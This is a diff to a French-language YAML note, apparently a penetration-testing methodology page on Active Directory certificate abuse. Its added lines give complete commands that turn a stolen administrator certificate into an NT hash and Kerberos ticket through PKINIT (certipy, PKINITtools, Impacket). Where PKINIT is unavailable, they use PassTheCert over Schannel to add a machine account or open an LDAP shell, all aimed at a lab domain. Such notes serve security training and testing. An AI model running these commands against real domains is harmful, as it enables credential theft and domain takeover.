@@ -31,5 +31,7 @@ sections:
       - "Variante **Schannel** : LDAPS, RDP ou IIS avec le certificat, quand PKINIT n'est pas possible."
   - titre: Outils
     points:
-      - "`certipy auth -pfx admin.pfx -dc-ip 10.0.0.10`"
-      - "Côté Linux : `getnthash.py -key-of-key domaine/administrateur -pfx admin.pfx`"
+
+      - "`certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10` — PKINIT : hash NT et ticket (`export KRB5CCNAME=administrateur.ccache`) ; `-ldap-shell` pour Schannel."
+      - "PKINITtools : `gettgtpkinit.py -cert-pfx administrateur.pfx -pfx-pass '' domaine.lab/administrateur administrateur.ccache` puis `getnthash.py domaine.lab/administrateur -key <clé_AS-REP>` ; Impacket seul : `getTGT.py -cert-pfx administrateur.pfx -pfx-pass '' -dc-ip 10.0.0.10 domaine.lab/administrateur`."
+      - "Sans PKINIT, PassTheCert (AlmondOffSec) : `certipy cert -pfx administrateur.pfx -nocert -out administrateur.key` et `-nokey -out administrateur.crt`, puis `python3 passthecert.py -action add_computer -crt administrateur.crt -key administrateur.key -domain domaine.lab -dc-ip 10.0.0.10` ou `PassTheCert.exe --server dc01.domaine.lab --cert-path administrateur.pfx --start-tls --whoami`."
